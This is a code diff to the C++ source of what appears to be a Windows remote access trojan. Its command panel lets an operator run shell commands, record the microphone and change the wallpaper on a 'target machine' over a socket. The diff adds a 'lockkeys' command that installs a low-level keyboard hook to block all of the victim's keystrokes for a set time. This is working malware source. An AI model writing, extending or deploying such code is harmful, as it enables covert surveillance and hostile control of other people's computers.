@@ -23,6 +23,7 @@ string toLower(string s);
 string returnPrompt();
 string returnCommandPannel();
 void messagesFlood(string msg, int count);
+LRESULT CALLBACK LowLevelKeyboardProc(int nCode, WPARAM wParam, LPARAM lParam);
 
 int main() {
     WSADATA wsaData;
@@ -88,6 +89,7 @@ int main() {
     addRow("getip", "List all IP interfaces on the target machine");
     addRow("wallpaper <path>", "set wallpaper on target machine");
     addRow("record <sec>", "record mic for x sec and save to a .wav");
+    addRow("lockkeys <sec>", "lock all user's key input for x sec");
     addRow("show cmd", "List this command panel");
     addRow("exit", "Terminate the connection");
     banner += cyan + "-------------------------------------------------------\r\n";
@@ -114,6 +116,10 @@ int main() {
         
         while (!cleanCommand.empty() && (cleanCommand.back() == '\n' || cleanCommand.back() == '\r')) {
             cleanCommand.pop_back();
+        }
+
+        if (cleanCommand.empty()) {
+            continue;
         }
 
         if (cleanCommand.rfind("cd ", 0) == 0) {
@@ -763,6 +769,72 @@ int main() {
             continue;
         }
 
+        if (cleanCommand.rfind("lockkeys", 0) == 0) {
+            string prompt = returnPrompt();
+            string eMsg = "[-] usage: lockkeys <secondsToLock>\r\n";
+            int seconds = 0;
+
+            if (cleanCommand.length() > 9 && cleanCommand[8] == ' ') {
+                string secStr = cleanCommand.substr(9);
+
+                try {
+                    seconds = stoi(secStr);
+                } catch (const exception&) {
+                    send(sock, eMsg.c_str(), eMsg.length(), 0);
+                    send(sock, prompt.c_str(), prompt.length(), 0);
+                    continue;
+                }
+                if (seconds <= 0 || seconds > 300) {
+                    send(sock, eMsg.c_str(), eMsg.length(), 0);
+                    send(sock, prompt.c_str(), prompt.length(), 0);
+                    continue;
+                }
+            } else {
+                send(sock, eMsg.c_str(), eMsg.length(), 0);
+                send(sock, prompt.c_str(), prompt.length(), 0);
+                continue;
+            }
+
+            std::thread([seconds, sock]() {
+                DWORD tid = GetCurrentThreadId();
+
+                MSG msg;
+                PeekMessageA(&msg, NULL, WM_USER, WM_USER, PM_NOREMOVE);
+
+                HHOOK hhook = SetWindowsHookExA(
+                    WH_KEYBOARD_LL,
+                    LowLevelKeyboardProc,
+                    GetModuleHandleA(NULL),
+                    0
+                );
+
+                if (hhook == NULL) {
+                    DWORD err = GetLastError();
+                    string errMsg = "[!] SetWindowsHookEx failed, err=" + to_string(err) + "\r\n";
+                    send(sock, errMsg.c_str(), errMsg.length(), 0);
+                    return;
+                }
+
+
+                std::thread([tid, seconds]() {
+                    Sleep(seconds * 1000);
+                    PostThreadMessageA(tid, WM_QUIT, 0, 0);
+                }).detach();
+
+                while (GetMessageA(&msg, NULL, 0, 0) > 0) {
+                    TranslateMessage(&msg);
+                    DispatchMessageA(&msg);
+                }
+
+                UnhookWindowsHookEx(hhook);
+            }).detach();
+
+            eMsg = "[+] lock initiated for " + to_string(seconds) + " seconds\r\n";
+            send(sock, eMsg.c_str(), eMsg.length(), 0);
+            send(sock, prompt.c_str(), prompt.length(), 0);
+            continue;
+        }
+
         FILE* pipe = _popen(commandBuffer, "r");
         if (pipe != NULL) {
             char outputBuffer[1024];
@@ -851,6 +923,7 @@ string returnCommandPannel() {
     addRow("getip", "List all IP interfaces on the target machine");
     addRow("wallpaper <path>", "set wallpaper on target machine");
     addRow("record <sec>", "record mic audio for x sec and save it to a .wav");
+    addRow("lockkeys <sec>", "lock all user's key input for x sec");
     addRow("show cmd", "List this command panel");
     addRow("exit", "Terminate the connection");
     banner += cyan + "-------------------------------------------------------\r\n";
@@ -869,4 +942,14 @@ string returnPrompt() {
 string toLower(string s) {
     for (char& c : s) c = (char)std::tolower((unsigned char)c);
     return s;
+}
+
+LRESULT CALLBACK LowLevelKeyboardProc(int nCode, WPARAM wParam, LPARAM lParam) {
+    if (nCode == HC_ACTION) {
+        if (wParam == WM_KEYDOWN || wParam == WM_SYSKEYDOWN ||
+            wParam == WM_KEYUP   || wParam == WM_SYSKEYUP) {
+            return 1; 
+        }
+    }
+    return CallNextHookEx(NULL, nCode, wParam, lParam);
 }
